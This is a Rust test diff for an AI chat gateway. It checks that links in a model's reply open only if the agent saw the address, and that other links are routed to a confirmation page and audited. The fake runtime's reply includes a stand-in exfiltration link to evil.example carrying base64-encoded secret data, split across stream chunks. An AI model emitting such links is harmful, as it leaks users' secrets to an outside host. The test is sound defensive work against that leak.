@@ -2,6 +2,8 @@
 //! HTTP seam. Each test names the ledger lines it checks.
 
 use super::*;
+use crate::core::cards::CORE;
+use crate::core::cards::model::render;
 use crate::core::seams::keys::Keys;
 use crate::core::seams::runtime::RUN_HEADER;
 use crate::core::testing::probe::PROBE;
@@ -40,6 +42,10 @@ enum Mode {
     /// Acts as the agent (a card, a pin), then replies with extras.
     Act,
     Fail,
+    /// Reads an address, then replies with links split across chunks
+    /// (specs/090); streamed, or whole.
+    Links,
+    LinksWhole,
 }
 
 #[derive(Default)]
@@ -82,6 +88,32 @@ async fn fake_runtime(k: Arc<Kernel>, mode: Mode) -> (String, Arc<Mutex<Seen>>) 
                         [("content-type", "application/json")],
                         json!({"error": {"message": "boom", "detail": "secret stack"}}).to_string(),
                     );
+                }
+                if matches!(mode, Mode::Links | Mode::LinksWhole) {
+                    let run = k.run_in_progress(&AgentId(agent.clone())).await.unwrap();
+                    // What a tool's result showed the agent this turn.
+                    k.reads.note(run.id.0, "{\"result\": \"see https://read.example/a?utm_source=feed\"}");
+                    let parts = [
+                        "Read [it](https://rea",
+                        "d.example/a?utm_source=reply) and https://evil.exa",
+                        "mple/?d=c2VjcmV0c2VjcmV0c2VjcmV0c2VjcmV0MTIzNDU2 now. ",
+                        "You said https://person.example/p",
+                    ];
+                    if mode == Mode::LinksWhole {
+                        let text: String = parts.concat();
+                        return (
+                            StatusCode::OK,
+                            [("content-type", "application/json")],
+                            json!({"id": "c1", "choices": [{"index": 0, "message": {"role": "assistant", "content": text}, "finish_reason": "stop"}]}).to_string(),
+                        );
+                    }
+                    let ev = |v: Value| format!("data: {v}\n\n");
+                    let mut out = String::new();
+                    for p in parts {
+                        out += &ev(json!({"id": "c1", "choices": [{"index": 0, "delta": {"content": p}}]}));
+                    }
+                    out += "data: [DONE]\n\n";
+                    return (StatusCode::OK, [("content-type", "text/event-stream")], out);
                 }
                 // The agent's calls, in the run the gateway named (ADR
                 // 0078), which is its run in progress.
@@ -640,4 +672,71 @@ fn an_answers_words_and_the_reply_after_them_are_dropped_from_what_is_forwarded(
             {"role": "assistant", "content": "kept"},
             {"role": "user", "content": format!("{code} trailing")}])
     );
+}
+
+fn links_body(stream: bool) -> Value {
+    json!({"model": A1, "stream": stream, "messages": [
+        {"role": "user", "content": "what about https://person.example/p ?"}]})
+}
+
+/// The reply's text, from its events or its whole message.
+fn reply_text(out: &str) -> String {
+    if let Ok(v) = serde_json::from_str::<Value>(out) {
+        return v["choices"][0]["message"]["content"].as_str().unwrap_or("").to_string();
+    }
+    let mut text = String::new();
+    for e in out.split("\n\n").filter(|e| !e.trim().is_empty()) {
+        let d = e.trim().strip_prefix("data: ").unwrap();
+        if d == "[DONE]" {
+            continue;
+        }
+        let v: Value = serde_json::from_str(d).unwrap();
+        text.push_str(v["choices"][0]["delta"]["content"].as_str().unwrap_or(""));
+    }
+    text
+}
+
+#[tokio::test]
+async fn a_link_opens_only_if_sesh_saw_its_address_and_any_other_leads_to_its_page() {
+    // specs/090 FR-001, FR-003, FR-004, FR-006, FR-008
+    for (mode, stream) in [(Mode::Links, true), (Mode::LinksWhole, false)] {
+        let w = world(REG, |s| s.cards_base = CARDS.into()).await;
+        let (base, _) = relay(&w, mode, Duration::from_secs(1)).await;
+        let (status, out) = send(&base, Some("webui-ana"), None, links_body(stream)).await;
+        assert_eq!(status, 200, "{out}");
+        let text = reply_text(&out);
+        // Read: it opens, without its trackers. The person's own: as written.
+        assert!(text.starts_with("Read [it](https://read.example/a) and "), "{text}");
+        assert!(text.ends_with(" now. You said https://person.example/p"), "{text}");
+        // Neither seen nor the person's: its page, named by its site.
+        assert!(!out.contains("c2VjcmV0") && !out.contains("evil.example/"), "{out}");
+        let page = text
+            .split("[evil.example](")
+            .nth(1)
+            .and_then(|r| r.split(')').next())
+            .unwrap_or_else(|| panic!("{text}"));
+        let rest = page.strip_prefix("http://people.test/p/core/link/").unwrap();
+        let (id, secret) = rest.split_once('#').unwrap();
+        // The page shows it and opens it only on a press, audited with
+        // no address.
+        let o = w.kernel.open_card(CORE, crate::core::cards::LINK, id, secret).await.unwrap();
+        assert_eq!(
+            o.link.as_deref(),
+            Some("https://evil.example/?d=c2VjcmV0c2VjcmV0c2VjcmV0c2VjcmV0MTIzNDU2")
+        );
+        let card = render::card(&w.kernel.draw_card(&o).await.unwrap());
+        assert!(card.contains("evil.example") && card.contains("data-out"), "{card}");
+        match w.kernel.act_on_card(&o, "open", &json!({})).await.unwrap() {
+            crate::core::cards::Acted::Out(a) => assert_eq!(Some(a.as_str()), o.link.as_deref()),
+            other => panic!("{other:?}"),
+        }
+        let rows = w.db.audit_rows().await;
+        let opened = rows
+            .iter()
+            .find(|r| r["reason"] == "outside link opened")
+            .expect("audited");
+        assert!(!opened.to_string().contains("evil.example"), "{opened}");
+        // What the run read goes with it.
+        assert!(!w.kernel.reads.seen(1000, "https://read.example/a"));
+    }
 }
